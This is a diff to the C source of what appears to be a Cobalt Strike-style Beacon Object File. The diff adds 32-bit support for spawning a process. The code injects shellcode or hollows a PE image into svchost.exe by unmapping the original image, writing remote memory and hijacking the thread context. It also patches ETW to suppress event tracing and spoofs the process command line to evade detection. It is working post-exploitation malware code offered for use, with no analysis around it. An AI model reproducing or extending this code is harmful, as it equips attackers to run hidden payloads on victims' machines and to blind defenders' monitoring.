@@ -20,8 +20,12 @@
 #define POLL_INTERVAL_MS   100
 #define OUTPUT_CHUNK_MAX   (1024 * 64)
 
+#ifdef _WIN64
 #define DEFAULT_SPAWNTO_X64 "C:\\Windows\\System32\\svchost.exe"
 #define DEFAULT_SPAWNTO_X86 "C:\\Windows\\SysWOW64\\svchost.exe"
+#else
+#define DEFAULT_SPAWNTO_X86 "C:\\Windows\\System32\\svchost.exe"
+#endif
 
 /* ================================================================
  *  Minimal libc
@@ -581,14 +585,28 @@ void go(char *rawArgs, int rawLen) {
     if (mode == MODE_PE) {
         if (!ParsePE(hdrBuf, hdrPeek, &peInfo)) goto cleanup;
         isX86 = !peInfo.is64;
+#ifndef _WIN64
+        if (peInfo.is64) {
+            BeaconPrintf(CALLBACK_ERROR, "x64 PE not supported from x86 BOF");
+            goto cleanup;
+        }
+#endif
     }
+
+#ifndef _WIN64
+    isX86 = TRUE;
+#endif
 
     /* ---- Pick spawnto ---- */
     const char *spawntoA;
     if (spawnto && spawnto[0]) {
         spawntoA = spawnto;
     } else {
+#ifdef _WIN64
         spawntoA = isX86 ? DEFAULT_SPAWNTO_X86 : DEFAULT_SPAWNTO_X64;
+#else
+        spawntoA = DEFAULT_SPAWNTO_X86;
+#endif
     }
 
 
@@ -619,6 +637,7 @@ void go(char *rawArgs, int rawLen) {
 
         SIZE_T bw = 0;
 
+#ifdef _WIN64
         if (isX86) {
             /* x86 shellcode in WoW64 process: write a 64-bit trampoline
                that transitions to 32-bit mode via retf, then runs the SC.
@@ -665,6 +684,22 @@ void go(char *rawArgs, int rawLen) {
             KERNEL32$SetThreadContext(sctx.pi.hThread, &ctx);
 
         }
+#else
+        {
+            /* x86 BOF: native x86 shellcode — direct EIP hijack */
+            KERNEL32$WriteProcessMemory(sctx.pi.hProcess, pSc, payload, payloadSize, &bw);
+
+            DWORD oldProt = 0;
+            KERNEL32$VirtualProtectEx(sctx.pi.hProcess, pSc, payloadSize, PAGE_EXECUTE_READ, &oldProt);
+
+            CONTEXT ctx;
+            xmemset(&ctx, 0, sizeof(ctx));
+            ctx.ContextFlags = CONTEXT_ALL;
+            KERNEL32$GetThreadContext(sctx.pi.hThread, &ctx);
+            ctx.Eip = (DWORD)(ULONG_PTR)pSc;
+            KERNEL32$SetThreadContext(sctx.pi.hThread, &ctx);
+        }
+#endif
 
         PatchETW(sctx.pi.hProcess);
         ok = TRUE;
@@ -681,6 +716,7 @@ void go(char *rawArgs, int rawLen) {
             KERNEL32$LocalFree(hdr); SpawnCleanup(&sctx, FALSE); goto cleanup;
         }
 
+#ifdef _WIN64
         if (pi2.is64) {
             /* ---- x64 PE HOLLOWING ---- */
             CONTEXT ctx;
@@ -840,6 +876,79 @@ void go(char *rawArgs, int rawLen) {
             }
 
         }
+#else
+        {
+            /* ---- x86 BOF: NATIVE x86 PE HOLLOWING ---- */
+            CONTEXT ctx;
+            xmemset(&ctx, 0, sizeof(ctx));
+            ctx.ContextFlags = CONTEXT_ALL;
+            if (!KERNEL32$GetThreadContext(sctx.pi.hThread, &ctx)) {
+                BeaconPrintf(CALLBACK_ERROR, "GetThreadContext: %lu", KERNEL32$GetLastError());
+                KERNEL32$LocalFree(hdr); SpawnCleanup(&sctx, FALSE); goto cleanup;
+            }
+
+            ULONG_PTR pebAddr = ctx.Ebx;
+            DWORD origBase32 = 0;
+            SIZE_T br = 0;
+            KERNEL32$ReadProcessMemory(sctx.pi.hProcess, (PVOID)(pebAddr + 0x08),
+                &origBase32, sizeof(origBase32), &br);
+
+            NTDLL$NtUnmapViewOfSection(sctx.pi.hProcess, (PVOID)(ULONG_PTR)origBase32);
+
+            BOOL hasRelocs = (pi2.relocDir.Size > 0 && pi2.relocDir.VirtualAddress > 0);
+            BYTE *pRemote = NULL;
+            if (hasRelocs) {
+                pRemote = (BYTE*)KERNEL32$VirtualAllocExNuma(sctx.pi.hProcess,
+                    (PVOID)(ULONG_PTR)origBase32, pi2.sizeOfImage,
+                    MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE, 0);
+                if (!pRemote)
+                    pRemote = (BYTE*)KERNEL32$VirtualAllocExNuma(sctx.pi.hProcess,
+                        (PVOID)pi2.imageBase, pi2.sizeOfImage,
+                        MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE, 0);
+            } else {
+                pRemote = (BYTE*)KERNEL32$VirtualAllocExNuma(sctx.pi.hProcess,
+                    (PVOID)pi2.imageBase, pi2.sizeOfImage,
+                    MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE, 0);
+                if (!pRemote)
+                    pRemote = (BYTE*)KERNEL32$VirtualAllocExNuma(sctx.pi.hProcess,
+                        (PVOID)(ULONG_PTR)origBase32, pi2.sizeOfImage,
+                        MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE, 0);
+            }
+            if (!pRemote)
+                pRemote = (BYTE*)KERNEL32$VirtualAllocExNuma(sctx.pi.hProcess, NULL,
+                    pi2.sizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE, 0);
+            if (!pRemote) {
+                BeaconPrintf(CALLBACK_ERROR, "VirtualAllocEx: %lu", KERNEL32$GetLastError());
+                KERNEL32$LocalFree(hdr); SpawnCleanup(&sctx, FALSE); goto cleanup;
+            }
+
+            WritePEToChild(sctx.pi.hProcess, pRemote, payload, payloadSize, hdr, &pi2);
+
+            ULONG_PTR delta = (ULONG_PTR)pRemote - pi2.imageBase;
+            if (delta != 0) {
+                int rc = ApplyRelocationsRemote(sctx.pi.hProcess, pRemote, &pi2, delta);
+                if (rc < 0) { KERNEL32$LocalFree(hdr); SpawnCleanup(&sctx, FALSE); goto cleanup; }
+
+                PIMAGE_DOS_HEADER pD = (PIMAGE_DOS_HEADER)hdr;
+                DWORD newImgBase32 = (DWORD)(ULONG_PTR)pRemote;
+                SIZE_T bw2 = 0;
+                KERNEL32$WriteProcessMemory(sctx.pi.hProcess,
+                    pRemote + pD->e_lfanew + offsetof(IMAGE_NT_HEADERS32, OptionalHeader) +
+                    offsetof(IMAGE_OPTIONAL_HEADER32, ImageBase),
+                    &newImgBase32, sizeof(newImgBase32), &bw2);
+            }
+
+            DWORD newBase32 = (DWORD)(ULONG_PTR)pRemote;
+            SIZE_T bw3 = 0;
+            KERNEL32$WriteProcessMemory(sctx.pi.hProcess, (PVOID)(pebAddr + 0x08),
+                &newBase32, sizeof(newBase32), &bw3);
+
+            KERNEL32$FlushInstructionCache(sctx.pi.hProcess, pRemote, pi2.sizeOfImage);
+
+            ctx.Eax = (DWORD)((ULONG_PTR)pRemote + pi2.entryPointRva);
+            KERNEL32$SetThreadContext(sctx.pi.hThread, &ctx);
+        }
+#endif
 
         /* ETW + command line spoof (both architectures) */
         PatchETW(sctx.pi.hProcess);
@@ -855,6 +964,7 @@ void go(char *rawArgs, int rawLen) {
             else
                 MSVCRT$_snprintf(realCmd, sizeof(realCmd) - 1, "%s", bn);
 
+#ifdef _WIN64
             if (pi2.is64) {
                 /* x64: spoof 64-bit PEB CommandLine */
                 SpoofCommandLine(sctx.pi.hProcess, realCmd);
@@ -900,6 +1010,10 @@ void go(char *rawArgs, int rawLen) {
                 /* Also spoof 64-bit PEB for tools that check both */
                 SpoofCommandLine(sctx.pi.hProcess, realCmd);
             }
+#else
+            /* x86 BOF: spoof native x86 PEB CommandLine */
+            SpoofCommandLine(sctx.pi.hProcess, realCmd);
+#endif
         }
 
         KERNEL32$LocalFree(hdr);
